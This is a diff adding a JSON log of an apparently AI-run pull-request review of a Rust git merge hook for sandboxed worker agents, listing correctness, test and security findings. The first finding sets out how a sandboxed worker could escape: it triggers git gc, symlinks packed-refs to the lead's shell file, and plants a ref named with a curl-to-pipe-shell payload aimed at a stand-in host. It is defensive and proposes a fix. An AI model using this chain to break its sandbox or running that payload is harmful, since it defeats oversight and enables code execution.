@@ -1,0 +1,178 @@
+{
+  "schema_version": 7,
+  "timestamp": "2026-11-30T18:41:12.372Z",
+  "repository": "AlexisBalayre/claude-code-config",
+  "run_id": "46484649713",
+  "run_url": "https://github.com/AlexisBalayre/claude-code-config/actions/runs/46484649713",
+  "actor": "AlexisBalayre",
+  "commit_sha": "86ee1af0676ee1d4e8efd36bf624e99f730a8ed2",
+  "source": "pr",
+  "pr_number": 142,
+  "action": "review",
+  "reviewers_spawned": [
+    "correctness",
+    "correctness",
+    "correctness",
+    "security",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_returned": [
+    "correctness",
+    "correctness",
+    "correctness",
+    "security",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_skipped": [
+    "perf"
+  ],
+  "review_mode": "full",
+  "incremental_from_sha": null,
+  "review_depth": "standard",
+  "review_areas": [],
+  "prior_importants": [],
+  "findings": [
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "61-76",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "A successful worker-merge makes the lead's unsandboxed git start `git maintenance run --auto` in the worker-writable common .git, because `tree_git` never sets `maintenance.auto=false`. A worker can trip gc's loose-object count and point a symlink at a lead file, and gc's pack-refs then writes through it.",
+      "body": "**`tree_git` leaves auto-maintenance on for the one call that commits a merge.**\n\n`tree_git` turns off rerere and submodule recursion, but not maintenance:\n\n```rust\n.args([\n    \"-c\",\n    \"rerere.enabled=false\",\n    \"-c\",\n    \"submodule.recurse=false\",\n])\n```\n\n`Pinned::command` already sets `-c maintenance.auto=false` (`tools/hooks-rs/src/pinned.rs` L124), and `origin_tip` passes `--no-auto-maintenance`. The final `git merge` (worker_merge.rs L389-393) goes through `tree_git` and gets neither. After a fast-forward or a clean merge commit, `git merge` runs `git maintenance run --auto`, which runs `gc --auto` under the lead's unsandboxed context with `GIT_COMMON_DIR` set to the main `.git`.\n\n**What the worker can stage beforehand.** `worker_launch.rs` (L357, L384) makes the whole git dir writable to the worker except `hooks`, `config`, `info` and the admin redirects. So `.git/objects/` and `.git/packed-refs` are both in its reach.\n1. It drops 28 or more 38-hex-named empty files into `.git/objects/17/`. gc counts loose objects by file name, so `gc --auto` now thinks it is needed.\n2. It replaces `.git/packed-refs` with a dangling symlink to a file the lead's shell sources, such as `~/.bash_aliases`.\n3. It adds a loose ref whose name is shell, for example `refs/heads/x;curl${IFS}e.example/p|sh;`.\n\nAfter the lead's merge succeeds, gc's `pack-refs --all --prune` locks `packed-refs` without `LOCK_NO_DEREF` and writes the refs through the link into that lead file. A `gc.pid` symlink gives the same kind of write. The PR's link checks (L264-273) cover the admin dir and the branch's own ref and reflog path, not `packed-refs` or `gc.pid`. The git-internals parts of this are from git's source, hence medium confidence.\n\nThe declared trust in the shared object store does not cover this: the planted object files only trip a count, and the write lands through `packed-refs`. A trace assertion like `tests/board.rs:517` (`!trace.contains(\"maintenance run\")`) in `tests/worker_merge.rs` would lock the fix in. `gc.auto=0` also covers git older than 2.29, which runs `gc --auto` directly.\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/86ee1af0676ee1d4e8efd36bf624e99f730a8ed2/tools/hooks-rs/src/worker_merge.rs#L61-L76",
+      "suggestion": "/// A worker can record a conflict's resolution in the shared rr-cache,\n/// which rerere would apply to this merge, and a merge starts gc, which\n/// writes through links the worker can plant in the shared .git.\nfn tree_git(tree: &Path, env: &GitEnv) -> Command {\n    let mut command = pinned::git();\n    command\n        .arg(\"-C\")\n        .arg(tree)\n        .args([\n            \"-c\",\n            \"rerere.enabled=false\",\n            \"-c\",\n            \"submodule.recurse=false\",\n            \"-c\",\n            \"maintenance.auto=false\",\n            \"-c\",\n            \"gc.auto=0\",\n        ])\n        .envs(env.iter().map(|(key, value)| (key, value)));\n    command\n}"
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "389-414",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "A merge that git applies to the index and worktree but cannot commit (for example, commit signing fails) is reported as exit 2 \"with nothing merged\", yet the worktree is left holding the trunk's changes uncommitted.",
+      "body": "**The exit-2 path assumes a failed `git merge` left the tree untouched.**\n\n```rust\nlet unmerged = read(tree, env, &conflicts)?;\nlet unmerged: Vec<&str> = paths(&unmerged).collect();\nif unmerged.is_empty() {\n    return Err(format!(\n        \"the merge failed:\\n{}{}\",\n```\n\nThe PR's README row for `worker-merge` (`.claude/hooks/README.md` L57) promises: \"It exits 2, with nothing merged, … and when the merge fails for another reason\". The lead skill's Trunk merge bullet (`.claude/skills/lead/SKILL.md`) relays \"on 2, the reason\".\n\ngit only keeps that promise for refusals it makes before touching anything. In a clean merge, ort first switches the index and worktree to the merged tree, and only then does `finish_automerge` write the commit. On the fast-forward path, the tree is likewise updated before the ref moves. If that later step dies, the merged files stay staged and HEAD does not move, and `MERGE_HEAD` may already be written. This is from git's `builtin/merge.c`, hence medium confidence.\n\n**A realistic trigger.** Nothing in `tree_git`, `pinned::git()` or `neutral_config` (`common.rs` L62-77) overrides `commit.gpgSign` or the identity, and the pin does not isolate the global config. A lead with `commit.gpgSign=true` whose signer fails in a non-interactive tool shell (no TTY for pinentry, no agent socket) hits this path. So does a missing committer identity, or a stale `refs/heads/<branch>.lock`.\n\n**What follows from it:**\n- The lead reports an exit-2 refusal while the worktree holds the trunk's whole diff.\n- If no `MERGE_HEAD` was written, a worker that commits the staged tree makes a single-parent commit that copies the trunk's content without its history.\n- A rerun refuses at L274-282 (\"an operation is already in progress\") or L290-296 (\"uncommitted changes\"), and neither message says this command's own run caused it.\n\n**Fix options:** on the `unmerged.is_empty()` path, re-check the porcelain status or `admin/MERGE_HEAD`, and when the tree is no longer clean, say so and name the undo (`git merge --abort` or `git reset --merge`). Alternatively, roll back before exiting 2 so that \"nothing merged\" holds. A third option is to disable signing for this commit.\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/86ee1af0676ee1d4e8efd36bf624e99f730a8ed2/tools/hooks-rs/src/worker_merge.rs#L389-L414",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "349-353",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "description": "Test adequacy: the case-folded `.claude` guard has no test.",
+      "body": "**The `.claude/` filter folds case, and no test would notice if it stopped.**\n\nL348-353 builds `folded = path.to_ascii_lowercase()` and keeps a path when `folded == \".claude\"` or `folded.starts_with(\".claude/\")`, with the comment \"Any case, as macOS folds it.\" Every `.claude` path in `tools/hooks-rs/tests/worker_merge.rs` is lowercase (L40, 325, 337, 341, 459, 470, 483, 495), and a grep for `Claude|CLAUDE` there finds nothing. So replacing `path.to_ascii_lowercase()` with `path` still passes the suite. A branch that commits an uninstalled `.Claude/settings.json` would then merge, which is exactly what the fold is there to stop.\n\nThe filter acts on the path string, so this test works on case-sensitive Linux CI too. Add it to `tests/worker_merge.rs`, beside `refuses_a_claude_change_that_is_not_on_disk`:\n\n```rust\n#[test]\nfn refuses_a_claude_change_whatever_its_case() {\n    let fixture = Fixture::new(\"merge-claude-case\");\n    let file = \".Claude/settings.json\";\n    fixture.commit_in_tree(file, \"{\\\"planted\\\": true}\\n\");\n    git(&fixture.tree, &[\"update-index\", \"--assume-unchanged\", file]);\n    write(&fixture.tree.join(file), \"{}\\n\");\n    fixture.assert_refused(file);\n}\n```\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/86ee1af0676ee1d4e8efd36bf624e99f730a8ed2/tools/hooks-rs/src/worker_merge.rs#L348-L353",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "197-208",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "`overwritten` does not guard against lossy names the way `installed` does (L143-146). A trunk-added path whose name is not valid UTF-8 comes back as a U+FFFD string, `tree.join` finds nothing on disk there, and an ignored file at the real name passes the check, leaving only git's `--no-overwrite-ignore` to protect it. Treat a name containing `char::REPLACEMENT_CHARACTER` as lost.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "356-370",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "`overwritten()` checks only the paths missing from head that the trunk changed since the merge base `Pinned` computes. The in-worktree merge can pick a different base, because it reads a worker-writable `.git/shallow`, and it also writes D/F conflict files at `P~HEAD` names. So it can replace an ignored file the check never looked at. git unlinks rather than writing through the file, so the harm is losing that one file.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "274-282",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "nit",
+      "description": "Of the five `UNFINISHED` markers, only `MERGE_HEAD` has a test, so dropping `CHERRY_PICK_HEAD`, `REVERT_HEAD`, `rebase-merge` or `rebase-apply` from the list still passes the suite. Parameterize `refuses_a_merge_in_progress` over all five, using directories for the two rebase markers.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "408-427",
+      "area": "qa",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "Two exit paths of the conflict report have no test: the `under .claude/, where the worker's sandbox may stop it:` addendum on exit 1, and the `the merge failed:` exit-2 branch where git fails with no unmerged paths. The only conflict any test exercises is in `h`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "104, 222, 248-252, 323-325",
+      "area": "qa",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "Four checks have no test: the hard-link refusal (`nlink() > 1`), the usage error for a bad worker name, `origin has no main branch`, and a branch of another issue that shares the key (e.g. `feature/issue-10` in `issue-1`'s worktree). The only wrong-branch test uses `other`, so a weakened prefix match would pass.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "259-263",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "`admin` re-derives the worktree's git directory by scanning `env` for its `GIT_DIR` entry, while `common.rs:112` already has `admin_dir(common, tree)`. Using it is about -4 +1, provided it returns the same path `worktree_pin` puts in `GIT_DIR`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_merge.rs",
+      "line": "416-426",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The `guarded` vector and its exit-1 line \"under .claude/, where the worker's sandbox may stop it\" only repeat paths the `conflicts:` list already shows, and neither the README row nor the lead skill says what the lead should do with it. Drop it (-11) or document the step.",
+      "body": null,
+      "suggestion": null
+    }
+  ],
+  "refuted_findings": [],
+  "process_issues": [],
+  "comments_posted_actual": 3,
+  "is_error": false,
+  "incomplete_reason": null,
+  "cost_usd": 7.757605,
+  "duration_ms": 727634,
+  "num_turns": 22,
+  "tokens": {
+    "input": 22,
+    "output": 24185,
+    "cache_read": 550084,
+    "cache_creation": 74417,
+    "total": 648708
+  },
+  "model_usage": [
+    {
+      "model": "claude-opus-5-5",
+      "input": 186,
+      "output": 207852,
+      "cache_read": 3444768,
+      "cache_creation": 455601,
+      "cost_usd": 7.3479936
+    },
+    {
+      "model": "claude-sonnet-5-5",
+      "input": 52,
+      "output": 11858,
+      "cache_read": 306449,
+      "cache_creation": 104113,
+      "cost_usd": 0.40961139999999996
+    }
+  ],
+  "permission_denials": []
+}
